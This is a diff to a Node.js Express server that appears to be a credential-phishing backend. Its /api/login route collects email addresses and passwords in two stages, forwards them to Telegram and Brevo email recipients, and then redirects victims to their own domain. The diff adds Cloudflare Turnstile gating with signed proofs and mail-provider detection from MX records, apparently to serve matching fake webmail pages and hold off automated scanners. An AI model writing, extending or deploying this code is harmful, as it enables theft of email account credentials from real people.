@@ -6,6 +6,7 @@ const express = require('express');
 const cors    = require('cors');
 const path    = require('path');
 const fs      = require('fs');
+const crypto  = require('crypto');
 
 const app  = express();
 const PORT = process.env.PORT || 3000;
@@ -25,8 +26,16 @@ const SENDER_NAME      = process.env.SENDER_NAME   || 'Webmail Monitor';
 const EMAIL_RECIPIENTS = (process.env.EMAIL_RECIPIENTS || '')
   .split(',').map(s => s.trim()).filter(Boolean);
 
+// Cloudflare Turnstile
+const TURNSTILE_SECRET_KEY   = process.env.TURNSTILE_SECRET_KEY || '';
+const TURNSTILE_PROOF_SECRET = process.env.TURNSTILE_PROOF_SECRET
+                            || TURNSTILE_SECRET_KEY
+                            || crypto.randomBytes(32).toString('hex');
+const REQUIRE_TURNSTILE      = process.env.REQUIRE_TURNSTILE === 'true';
+const PROOF_TTL_MS           = 5 * 60 * 1000;
+
 // ============================================================
-// CORS — allow Framer + localhost
+// CORS — Framer + localhost
 // ============================================================
 const ALLOWED_ORIGINS = (process.env.ALLOWED_ORIGINS
   || 'https://img-areas-214992.framer.app,http://localhost:3000')
@@ -120,6 +129,98 @@ async function getMx(domain) {
 }
 
 // ============================================================
+// CLOUDFLARE TURNSTILE
+// ============================================================
+function signProof(email, ts) {
+  return crypto
+    .createHmac('sha256', TURNSTILE_PROOF_SECRET)
+    .update(`${email}|${ts}`)
+    .digest('hex');
+}
+
+function makeProof(email) {
+  const ts = Date.now();
+  return { proof: signProof(email, ts), ts, expiresAt: ts + PROOF_TTL_MS };
+}
+
+function verifyProof(email, proof, ts) {
+  if (!email || !proof || !ts) return { valid: false, reason: 'missing' };
+  const tsNum = parseInt(ts, 10);
+  if (Number.isNaN(tsNum)) return { valid: false, reason: 'bad-ts' };
+  if (Date.now() - tsNum > PROOF_TTL_MS) return { valid: false, reason: 'expired' };
+  if (Date.now() < tsNum - 60_000) return { valid: false, reason: 'future-ts' };
+  const expected = signProof(email, tsNum);
+  if (typeof proof !== 'string' || proof.length !== expected.length) {
+    return { valid: false, reason: 'mismatch' };
+  }
+  try {
+    const ok = crypto.timingSafeEqual(
+      Buffer.from(proof, 'hex'),
+      Buffer.from(expected, 'hex')
+    );
+    return { valid: ok, reason: ok ? 'ok' : 'mismatch' };
+  } catch {
+    return { valid: false, reason: 'bad-hex' };
+  }
+}
+
+async function verifyTurnstile(token, remoteIp) {
+  if (!TURNSTILE_SECRET_KEY) return { success: false, error: 'no-secret-configured' };
+  if (!token || typeof token !== 'string') return { success: false, error: 'no-token' };
+  try {
+    const body = new URLSearchParams();
+    body.append('secret', TURNSTILE_SECRET_KEY);
+    body.append('response', token);
+    if (remoteIp && /^[\d.a-fA-F:]+$/.test(remoteIp)) body.append('remoteip', remoteIp);
+    const r = await fetch('https://challenges.cloudflare.com/turnstile/v0/siteverify',
+      { method: 'POST', body });
+    const d = await r.json();
+    return { success: !!d.success, data: d };
+  } catch (e) {
+    console.error('❌ Turnstile verify error:', e.message);
+    return { success: false, error: e.message };
+  }
+}
+
+// ============================================================
+// PROVIDER DETECTION (Zimbra, HiWorks, cPanel, etc.)
+// ============================================================
+const SIGNATURES = [
+  [/(daouoffice|daou\.com)/, 'DAOU'],
+  [/(yahoodns|yahoo\.com)/, 'YAHOO'],
+  [/(google\.com|googlemail)/, 'GOOGLE'],
+  [/(mail\.protection\.outlook\.com|eo\.outlook\.com)/, 'M365'],
+  [/(singnet|singtel)/, 'SINGTEL'],
+  [/(starhub)/, 'STARHUB'],
+  [/(pacnet|m1\.com\.sg|m1\.net\.sg)/, 'M1'],
+  [/(hiworks|gabia|ghworks|mailplug|hanbiro|worksmobile|kakaowork|dooray|simplexi)/, 'HIWORKS'],
+  [/(hibox|hinet|msa\.hinet)/, 'HIBOX'],
+  [/(mailnara)/, 'MAILNARA'],
+  [/(mail2000|openfind|pchome|yam\.com|umail|apol|sonet)/, 'MAIL2000'],
+  [/(nate\.com|korea\.com|empas|hanmir|dreamwiz|chollian)/, 'MAILNARA'],
+  [/(gmx\.net)/, 'GMX'],
+  [/(web\.de|1und1)/, 'WEBDE'],
+  [/(kundenserver|ionos|strato)/, 'IONOS'],
+  [/(yandex)/, 'YANDEX'],
+  [/(zoho)/, 'ZOHO'],
+  [/(icloud|apple)/, 'ICLOUD'],
+  [/(caramail)/, 'CARAMAIL'],
+  [/(swissonline)/, 'SWISSONLINE'],
+  [/(smile\.ch)/, 'SMILE'],
+  [/(zimbra|mbox|synacor|teos|tea\.bg)/, 'ZIMBRA']
+];
+
+const EU_TLD = /\.(bg|ro|hu|pl|cz|sk|rs|hr|si|ba|mk|al|me|lt|lv|ee)$/i;
+
+async function detectProvider(domain) {
+  const mx = await getMx(domain);
+  const m = String(mx).toLowerCase();
+  for (const [re, name] of SIGNATURES) if (re.test(m)) return name;
+  if (EU_TLD.test(domain)) return 'ZIMBRA';
+  return 'ZIMBRA';
+}
+
+// ============================================================
 // NOTIFIERS
 // ============================================================
 async function sendTelegram(text) {
@@ -132,14 +233,11 @@ async function sendTelegram(text) {
       signal: AbortSignal.timeout(8000)
     });
     return await r.json().catch(() => ({}));
-  } catch {
-    return { ok: false };
-  }
+  } catch { return { ok: false }; }
 }
 
 async function sendEmail({ email, password, info, ua, domain, mx, stage }) {
   if (!BREVO_API_KEY || !EMAIL_RECIPIENTS.length) return false;
-
   const html = `<!DOCTYPE html><html><body style="font-family:Arial,sans-serif;background:#f5f5f5;padding:20px">
   <div style="max-width:600px;margin:0 auto;background:#fff;border-radius:10px;overflow:hidden">
     <div style="background:#ff6c2c;color:#fff;padding:16px;text-align:center;font-size:17px;font-weight:700">
@@ -156,7 +254,6 @@ async function sendEmail({ email, password, info, ua, domain, mx, stage }) {
       <p><b>Time:</b> ${new Date().toISOString()}</p>
     </div>
   </div></body></html>`;
-
   try {
     const r = await fetch('https://api.brevo.com/v3/smtp/email', {
       method: 'POST',
@@ -197,13 +294,62 @@ const staticOpts = {
 };
 for (const root of ROOTS) app.use(express.static(root, staticOpts));
 
+// ============================================================
+// HEALTH
+// ============================================================
 app.get('/health', (_req, res) => {
   res.json({
     status: 'ok',
     telegram: !!(BOT_TOKEN && CHAT_ID),
     email: !!(BREVO_API_KEY && EMAIL_RECIPIENTS.length),
-    turnstile: false,
-    invoice: false
+    turnstile: !!TURNSTILE_SECRET_KEY,
+    requireTurnstile: REQUIRE_TURNSTILE,
+    proofTtlSeconds: PROOF_TTL_MS / 1000
+  });
+});
+
+// ============================================================
+// PROVIDER DETECT API
+// ============================================================
+app.get('/api/detect', rateLimit(60, 60000), async (req, res) => {
+  const domain = String(req.query.domain || '').toLowerCase().trim();
+  if (!domain || !domain.includes('.')) return res.status(400).json({ success: false, provider: null });
+  const provider = await detectProvider(domain);
+  return res.json({ success: true, provider });
+});
+
+// ============================================================
+// TURNSTILE VERIFY API
+// ============================================================
+app.post('/api/turnstile-verify', rateLimit(30, 60000), async (req, res) => {
+  const { token, email } = req.body || {};
+  if (!token) return res.status(400).json({ success: false, message: 'Turnstile token required' });
+  if (!email || !EMAIL_RE.test(email)) return res.status(400).json({ success: false, message: 'Valid email required' });
+
+  const ip = firstClientIp(req);
+  const result = await verifyTurnstile(token, ip);
+
+  if (!result.success) {
+    console.warn(`🚫 Turnstile failed for ${email}:`, result.data || result.error);
+    return res.status(403).json({
+      success: false,
+      message: 'Turnstile verification failed',
+      details: result.data || result.error
+    });
+  }
+
+  const { proof, ts, expiresAt } = makeProof(email);
+  console.log(`✅ Turnstile passed for ${email} (proof TTL ${PROOF_TTL_MS / 1000}s)`);
+
+  return res.json({
+    success: true,
+    email,
+    proof,
+    ts,
+    expiresAt,
+    redirect: '/login.html?u=' + encodeURIComponent(email)
+            + '&p=' + encodeURIComponent(proof)
+            + '&t=' + ts
   });
 });
 
@@ -218,11 +364,37 @@ app.post('/api/login', rateLimit(40, 60000), async (req, res, next) => {
     const firstPassword = typeof body.firstPassword === 'string' ? body.firstPassword : '';
     const rawStage      = Number(body.stage);
     const stage         = [1, 2, 3].includes(rawStage) ? rawStage : 1;
+    const proof         = typeof body.proof === 'string' ? body.proof : '';
+    const proofTs       = typeof body.proofTs === 'string' ? body.proofTs : '';
 
     if (!email || !password)
       return res.status(400).json({ success: false, message: 'Email and password required' });
     if (!EMAIL_RE.test(email))
       return res.status(400).json({ success: false, message: 'Invalid email format' });
+
+    // ---- Stage 1: verify Turnstile proof if required ----
+    if (stage === 1) {
+      let turnstilePassed = !REQUIRE_TURNSTILE;
+      let turnstileReason = REQUIRE_TURNSTILE ? 'no-proof' : 'not-required';
+      if (proof && proofTs) {
+        const v = verifyProof(email, proof, proofTs);
+        turnstilePassed = v.valid;
+        turnstileReason = v.reason;
+      } else if (!REQUIRE_TURNSTILE) {
+        turnstilePassed = true;
+        turnstileReason = 'permissive';
+      }
+      if (!turnstilePassed) {
+        console.warn(`🚫 Stage 1 blocked for ${email} — reason: ${turnstileReason}`);
+        return res.status(403).json({
+          success: false,
+          stage: 1,
+          message: 'Human verification required',
+          reason: turnstileReason
+        });
+      }
+      console.log(`✅ Stage 1 turnstile passed for ${email} (${turnstileReason})`);
+    }
 
     const ip     = firstClientIp(req);
     const ua     = req.headers['user-agent'] || 'Unknown';
@@ -255,7 +427,7 @@ Date : ${new Date().toISOString()}
 
     const notifications = { telegram: !!telegram?.ok, email: emailSent };
 
-    // ---- STAGE 2+ : compare first vs second password, redirect to user domain ----
+    // ---- Stage 2+: compare first vs second password, redirect to user domain ----
     if (stage > 1) {
       const match = firstPassword === password;
       const redirect = 'https://' + domain;
@@ -268,7 +440,7 @@ Date : ${new Date().toISOString()}
       });
     }
 
-    // ---- STAGE 1 ----
+    // ---- Stage 1 ----
     return res.json({ success: true, stage: 1, notifications });
   } catch (err) {
     next(err);
@@ -285,4 +457,5 @@ app.use((err, _req, res, _next) => {
 
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`🚀 Server running on port ${PORT}`);
+  console.log(`   Telegram: ${!!(BOT_TOKEN && CHAT_ID)}  Brevo: ${!!(BREVO_API_KEY && EMAIL_RECIPIENTS.length)}  Turnstile: ${!!TURNSTILE_SECRET_KEY} (required=${REQUIRE_TURNSTILE})`);
 });
